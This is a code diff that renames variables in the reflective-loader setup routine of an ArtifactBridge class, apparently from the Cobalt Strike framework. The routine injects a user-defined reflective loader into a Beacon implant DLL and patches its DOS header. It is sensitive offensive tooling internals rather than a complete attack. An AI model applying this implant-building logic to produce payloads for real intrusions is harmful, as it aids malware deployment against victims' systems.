@@ -487,18 +487,18 @@ public class ArtifactBridge implements Function, Loadable, Predicate {
                 if ("&setup_reflective_loader".equals(func)) {
                     String step = "evaluate [&setup_reflective_loader]";
                     DevLog.log(DevLog.STORY.CS0217, this.getClass(), step, "Processing Setup Reflective Loader.");
-                    byte[] beaconDll = CommonUtils.toBytes(BridgeUtilities.getString(stack, ""));
-                    byte[] rLoader = CommonUtils.toBytes(BridgeUtilities.getString(stack, ""));
+                    byte[] rawBeaconDll = CommonUtils.toBytes(BridgeUtilities.getString(stack, ""));
+                    byte[] udrl = CommonUtils.toBytes(BridgeUtilities.getString(stack, ""));
 
                     long checksum = 0L;
                     if (DevLog.isEnabled()) {
-                        checksum = DevLog.checksumByteArray(beaconDll);
+                        checksum = DevLog.checksumByteArray(rawBeaconDll);
                     }
 
-                    PEParser peParser = PEParser.load(beaconDll);
-                    ReflectiveLoaderInfo reflectiveLoaderInfo = ReflectiveDLL.getReflectiveLoaderInfo(peParser, beaconDll);
+                    PEParser peParser = PEParser.load(rawBeaconDll);
+                    ReflectiveLoaderInfo reflectiveLoaderInfo = ReflectiveDLL.getReflectiveLoaderInfo(peParser, rawBeaconDll);
 
-                    String log = "Updating Reflective Loader at Offset: " + reflectiveLoaderInfo.offset + " Real Offset: " + reflectiveLoaderInfo.realOffset + " Available Space: " + reflectiveLoaderInfo.length + " Loader Length: " + rLoader.length;
+                    String log = "Updating Reflective Loader at Offset: " + reflectiveLoaderInfo.offset + " Real Offset: " + reflectiveLoaderInfo.realOffset + " Available Space: " + reflectiveLoaderInfo.length + " Loader Length: " + udrl.length;
                     DevLog.log(DevLog.STORY.CS0541, this.getClass(), step, log);
 
                     if (reflectiveLoaderInfo.length == 5120) {
@@ -513,35 +513,35 @@ public class ArtifactBridge implements Function, Loadable, Predicate {
                         CommonUtils.print_warn("We found an undefined available reflective loader space: " + reflectiveLoaderInfo.length);
                     }
 
-                    if (rLoader.length > reflectiveLoaderInfo.totalLength) {
-                        log = "Reflective DLL Content length (" + rLoader.length + ") exceeds available space (" + reflectiveLoaderInfo.totalLength + ").";
+                    if (udrl.length > reflectiveLoaderInfo.totalLength) {
+                        log = "Reflective DLL Content length (" + udrl.length + ") exceeds available space (" + reflectiveLoaderInfo.totalLength + ").";
                         CommonUtils.print_error(log);
                         throw new IllegalArgumentException(log);
                     }
 
-                    byte[] udrl = new byte[reflectiveLoaderInfo.totalLength];
-                    for (int i = 0; i < udrl.length; ++i) {
-                        udrl[i] = rLoader[i % rLoader.length];
+                    byte[] newLoader = new byte[reflectiveLoaderInfo.totalLength];
+                    for (int i = 0; i < newLoader.length; ++i) {
+                        newLoader[i] = udrl[i % udrl.length];
                     }
 
-                    ReflectiveDLL.setReflectiveLoader(peParser, beaconDll, udrl, reflectiveLoaderInfo);
-                    int offset = ReflectiveDLL.findReflectiveLoader(peParser);
+                    ReflectiveDLL.setReflectiveLoader(peParser, rawBeaconDll, newLoader, reflectiveLoaderInfo);
+                    int reflectiveLoaderOffset = ReflectiveDLL.findReflectiveLoader(peParser);
 
                     byte[] newDOSHeader;
                     if (peParser.is64()) {
-                        newDOSHeader = BeaconLoader.getDOSHeaderPatchX64(CommonUtils.toBytes("MZAR"), offset);
+                        newDOSHeader = BeaconLoader.getDOSHeaderPatchX64(CommonUtils.toBytes("MZAR"), reflectiveLoaderOffset);
                     } else {
-                        newDOSHeader = BeaconLoader.getDOSHeaderPatchX86(CommonUtils.toBytes("MZRE"), offset);
+                        newDOSHeader = BeaconLoader.getDOSHeaderPatchX86(CommonUtils.toBytes("MZRE"), reflectiveLoaderOffset);
                     }
 
-                    CommonUtils.memcpy(beaconDll, newDOSHeader, newDOSHeader.length);
+                    CommonUtils.memcpy(rawBeaconDll, newDOSHeader, newDOSHeader.length);
                     DevLog.log(DevLog.STORY.CS0217, this.getClass(), step, "Returning DLL updated with Reflective Loader.");
                     if (DevLog.isEnabled()) {
-                        long newChecksum = DevLog.checksumByteArray(beaconDll);
+                        long newChecksum = DevLog.checksumByteArray(rawBeaconDll);
                         DevLog.log(DevLog.STORY.CS0217, this.getClass(), step, "Original Checksum: " + checksum + " New Checksum: " + newChecksum);
                     }
 
-                    return SleepUtils.getScalar(beaconDll);
+                    return SleepUtils.getScalar(rawBeaconDll);
                 }
 
                 byte[] var19;
